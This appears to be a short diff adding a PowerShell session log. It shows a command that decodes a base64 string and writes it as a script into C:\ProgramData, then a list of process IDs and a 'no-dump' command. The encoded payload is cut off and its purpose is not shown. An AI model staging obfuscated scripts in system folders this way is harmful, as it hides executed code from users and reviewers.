@@ -1,0 +1,5 @@
+> ps [IO.File]::WriteAllText('C:\ProgramData\kier\pomiar.ps1',[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('IyBwb21pYXIucHMxIFtjb2xkXSA6IGFm …  [19.7 s]
+7312 RegulatedSpace
+8544 powershell
+2712 powershell
+> bez-zrzutu   [0.0 s]
